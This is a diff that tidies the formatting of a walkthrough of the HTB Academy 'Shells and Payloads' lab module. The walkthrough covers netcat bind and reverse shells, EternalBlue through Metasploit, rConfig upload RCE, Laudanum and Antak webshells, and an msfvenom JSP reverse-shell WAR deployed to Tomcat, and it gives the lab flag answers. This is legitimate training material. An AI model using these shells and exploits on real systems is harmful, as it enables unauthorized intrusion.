@@ -67,7 +67,6 @@ Throughout the module, those steps will be referred as 'login to the
 Linux/Windows target machine'.
 
 
-
 ### Anatomy of a Shell
 
 > **Lab Question (Page 2)**: Which two shell languages did we experiment with in this section? (Format: shellname&shellname)
@@ -100,7 +99,6 @@ $PSversiontable
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/shells-and-payloads/p003_01.jpg)
 *_Figure 3.1 — Lab execution and output verification (Page 3)_*
-
 
 
 ### Bind Shells
@@ -142,9 +140,6 @@ nc -nv <target-IP> 4444
 *_Figure 4.1 — Lab execution and output verification (Page 4)_*
 
 
-
-### Lets cat the flag in '/customscripts'
-
 And we are in.
 Lets cat the flag in '/customscripts':
 ```bash
@@ -156,7 +151,6 @@ cat /customscripts/flag.txt
 
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/shells-and-payloads/p005_02.jpg)
 *_Figure 5.2 — Lab execution and output verification (Page 5)_*
-
 
 
 ### Reverse Shells
@@ -183,7 +177,6 @@ nc -lnvp 4444
 ```
 
 
-
 now we need the reverse shell payload, lets go to the website:
 `https://www.revshells.com/`
 and set the attacker IP and the netcat listener port:
@@ -194,9 +187,6 @@ and set the attacker IP and the netcat listener port:
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/shells-and-payloads/p006_02.jpg)
 *_Figure 6.2 — Lab execution and output verification (Page 6)_*
 
-
-
-### machine
 
 #### Technical Methodology & Exploit Execution:
 
@@ -213,7 +203,6 @@ hostname
 
 ![Figure 7.4 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/shells-and-payloads/p007_04.jpg)
 *_Figure 7.4 — Lab execution and output verification (Page 7)_*
-
 
 
 ### Automating Payloads & Delivery with Metasploit
@@ -245,9 +234,6 @@ Lets concentrate on the smb service (port 445).
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/shells-and-payloads/p008_01.jpg)
 *_Figure 8.1 — Lab execution and output verification (Page 8)_*
 
-
-
-### shares we have access to
 
 #### Technical Methodology & Exploit Execution:
 
@@ -304,7 +290,6 @@ The non-trivial file in the user's Documents folder is 'staffsalaries.txt'.
 *_Figure 10.3 — Lab execution and output verification (Page 10)_*
 
 
-
 ### Infiltrating Windows
 
 > **Lab Question (Page 11)**: What file type is a text-based DOS script used to perform tasks from the cli? (answer with the file extension, e.g. '.something')
@@ -355,9 +340,6 @@ Eternal Blue' exploit.
 *_Figure 12.2 — Lab execution and output verification (Page 12)_*
 
 
-
-### Host is likely vulnerable. Lets proceed with the attack
-
 Lets start generating the payload, we will use Metasploit.
 ```bash
 msfconsole
@@ -395,7 +377,6 @@ cat C:/flag.txt
 *_Figure 13.3 — Lab execution and output verification (Page 13)_*
 
 
-
 ### Infiltrating Unix/Linux
 
 > **Lab Question (Page 14)**: What language is the payload written in that gets uploaded when executing rconfig_vendors_auth_file_upload_rce?
@@ -423,9 +404,6 @@ nmap -sV <target-IP>
 ![Figure 14.2 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/shells-and-payloads/p014_02.jpg)
 *_Figure 14.2 — Lab execution and output verification (Page 14)_*
 
-
-
-### what we will find
 
 It seems we are dealing with a web host, with additional services running.
 Lets enter the target machine in the browser for the web application and see
@@ -457,9 +435,6 @@ exploit
 *_Figure 15.2 — Lab execution and output verification (Page 15)_*
 
 
-
-### the root of the file
-
 We have a shell!
 We are told to find the hostname of the router in the devicedetails directory at
 the root of the file:
@@ -472,7 +447,6 @@ ls /devicedetails
 
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/shells-and-payloads/p016_02.jpg)
 *_Figure 16.2 — Lab execution and output verification (Page 16)_*
-
 
 
 ### Laudanum, One Webshell to Rule Them All
@@ -504,9 +478,6 @@ now lets go to the website:
 *_Figure 17.1 — Lab execution and output verification (Page 17)_*
 
 
-
-### we get to this page
-
 we get to this page:
 
 It seems it specifying some info about the target machine.
@@ -530,9 +501,6 @@ Lets modify it with nano.
 *_Figure 18.2 — Lab execution and output verification (Page 18)_*
 
 
-
-### case its '10.10.14.146')
-
 nano shell.aspx
 * assuming the terminal current directory is 'htb-ac-1099135' home directory,
 otherwise full path specification is required. *
@@ -553,9 +521,6 @@ Now that the file is uploaded, lets go in the browser to:
 *_Figure 19.2 — Lab execution and output verification (Page 19)_*
 
 
-
-### It will open the web shell
-
 > **Lab Question (Page 20)**: Where is the Laudanum aspx web shell located on Pwnbox? Submit the full path. (Format: /path/to/laudanum/aspx)
 >
 > **Flag / Answer**: `/usr/share/laudanum/aspx/shell.aspx`
@@ -572,7 +537,6 @@ we used that file in the previous question.
 *_Figure 20.2 — Lab execution and output verification (Page 20)_*
 
 
-
 ### Antak Webshell
 
 > **Lab Question (Page 21)**: Where is the Antak webshell located on Pwnbox? Submit the full path. (Format:/path/to/antakwebshell)
@@ -586,7 +550,6 @@ the path is directly given from the section's guide:
 
 We can also use the 'locate' command:
 locate antak.aspx
-
 
 
 Question: Establish a web shell with the target using the concepts covered in
@@ -609,9 +572,6 @@ similar method from last time.
 ![Figure 21.2 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/shells-and-payloads/p021_02.jpg)
 *_Figure 21.2 — Lab execution and output verification (Page 21)_*
 
-
-
-### lets open the file with nano text editor
 
 cp /usr/share/nishang/Antak-WebShell/antak.aspx /home/htb-
 ac-1099135/antak.aspx
@@ -640,9 +600,6 @@ and enter the credentials:
 *_Figure 22.3 — Lab execution and output verification (Page 22)_*
 
 
-
-### We get to a web powershell
-
 We get to a web powershell:
 
 *
@@ -662,7 +619,6 @@ whoami
 
 ![Figure 23.3 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/shells-and-payloads/p023_03.png)
 *_Figure 23.3 — Lab execution and output verification (Page 23)_*
-
 
 
 ### PHP Web Shells
@@ -694,9 +650,6 @@ Lets login with the default credentials: 'admin:admin':
 *_Figure 24.2 — Lab execution and output verification (Page 24)_*
 
 
-
-### And we go to 'Devices' → 'Vendors' → 'Add Vendor'
-
 #### Technical Methodology & Exploit Execution:
 
 burpsuite
@@ -712,9 +665,6 @@ before, when uploading the 'webshell.php' – we will enable the interceptor:
 ![Figure 25.3 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/shells-and-payloads/p025_03.jpg)
 *_Figure 25.3 — Lab execution and output verification (Page 25)_*
 
-
-
-### Lets scroll further down
 
 Lets scroll further down:
 
@@ -732,9 +682,6 @@ Then hit 'Forward' (several clicks may be required).
 *_Figure 26.3 — Lab execution and output verification (Page 26)_*
 
 
-
-### Lets run 'ls' to see the content of 'images/vendor'
-
 'Added new vendor webshell to Database'
 Now we turn off the interceptor, go back to the browser and navigate to:
 `https://10.129.68.11/images/vendor/webshell.php`
@@ -751,7 +698,6 @@ Lets run 'ls' to see the content of 'images/vendor':
 
 ![Figure 27.3 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/shells-and-payloads/p027_03.png)
 *_Figure 27.3 — Lab execution and output verification (Page 27)_*
-
 
 
 ### Capstone: Skills Assessment
@@ -778,9 +724,6 @@ Lets enter the provided password:
 ![Figure 28.2 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/shells-and-payloads/p028_02.jpg)
 *_Figure 28.2 — Lab execution and output verification (Page 28)_*
 
-
-
-### We will open the terminal
 
 We have RDP connected to the 'foothold' – a graphical Linux machine:
 
@@ -810,9 +753,6 @@ nmap 172.16.1.11
 *_Figure 29.4 — Lab execution and output verification (Page 29)_*
 
 
-
-### discovery with nmap
-
 > **Lab Question (Page 30)**: Exploit the target and gain a shell session. Submit the name of the folder located in C:\Shares\ (Format: all lower case)
 >
 > **Flag / Answer**: `dev-share`
@@ -835,9 +775,6 @@ enabled. Lets try to access it from the browser:
 ![Figure 30.1 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/shells-and-payloads/p030_01.png)
 *_Figure 30.1 — Lab execution and output verification (Page 30)_*
 
-
-
-### Lets open it
 
 `http://172.16.1.11:8080/`
 
@@ -876,13 +813,10 @@ And more importantly – we can deploy one of our own, in 'WAR' format:
 *_Figure 32.2 — Lab execution and output verification (Page 32)_*
 
 
-
-### 'msfvenom' tool, and the command
-
 #### Technical Methodology & Exploit Execution:
 
 msfvenom -p java/jsp_shell_reverse_tcp LHOST=`<attacker-IP>`
-LPORT=<listening port> -f war > backup.war
+LPORT=&lt;listening port> -f war > backup.war
 where in our case attacker IP will be the foothold IP - '172.16.1.5', and the
 listening port will be 4444:
 
@@ -903,9 +837,6 @@ machine. *
 ![Figure 33.3 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/shells-and-payloads/p033_03.png)
 *_Figure 33.3 — Lab execution and output verification (Page 33)_*
 
-
-
-### Now that the listener in active, lets deploy our payload
 
 Now that the listener in active, lets deploy our payload:
 
@@ -935,9 +866,6 @@ dir C:\Shares
 ![Figure 34.5 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/shells-and-payloads/p034_05.png)
 *_Figure 34.5 — Lab execution and output verification (Page 34)_*
 
-
-
-### '/etc/hosts/ in 'foothold'
 
 > **Lab Question (Page 35)**: What distribution of Linux is running on Host-2? (Format: distro name, all lower case)
 >
@@ -969,9 +897,6 @@ We get the result (though we will enter it as lower-case).
 ![Figure 35.2 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/shells-and-payloads/p035_02.jpg)
 *_Figure 35.2 — Lab execution and output verification (Page 35)_*
 
-
-
-### Attempting to enter it directly
 
 > **Lab Question (Page 36)**: What language is the shell written in that gets uploaded when using the 50064.rb exploit?
 >
@@ -1027,16 +952,12 @@ This is a Metasploit module.
 *_Figure 37.3 — Lab execution and output verification (Page 37)_*
 
 
-
-### Lets download it
-
 Lets download it:
 
 As 'Lightweight.rb'.
 Now lets install the module on the pwnbox's Metasploit:
 mkdir -p ~/.msf4/modules/auxiliary/custom/
 cp Lightweight.rb ~/.msf4/modules/auxiliary/custom/
-
 
 
 Now lets start Metasploit:
@@ -1063,9 +984,6 @@ we reload the installed modules, and look for our newly installed module:
 *_Figure 38.4 — Lab execution and output verification (Page 38)_*
 
 
-
-### Our module is at index 1
-
 Our module is at index 1:
 ```bash
 use 1
@@ -1089,14 +1007,10 @@ We need to set RHOSTS, and credentials.
 *_Figure 39.3 — Lab execution and output verification (Page 39)_*
 
 
-
-### 'foothold'
-
 Lets start with the RHOSTS – we will insert the blog subdomain:
 ```bash
 set RHOSTS blog.inlanefreight.local
 ```
-
 
 
 We also need credentials for login - Looking back at the credentials file found in
@@ -1159,9 +1073,6 @@ Here it is.
 *_Figure 41.2 — Lab execution and output verification (Page 41)_*
 
 
-
-### First lets determine the SMB version on the 'Host-3'
-
 > **Lab Question (Page 42)**: Exploit and gain a shell session with Host-3. Then submit the contents of C:\Users\Administrator\Desktop\Skills-flag.txt
 >
 > **Flag / Answer**: `One-H0st-Down!`
@@ -1197,9 +1108,6 @@ run
 ![Figure 42.2 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/shells-and-payloads/p042_02.png)
 *_Figure 42.2 — Lab execution and output verification (Page 42)_*
 
-
-
-### Host is likely vulnerable. Lets proceed with the attack
 
 ```bash
 Host is likely vulnerable. Lets proceed with the attack:
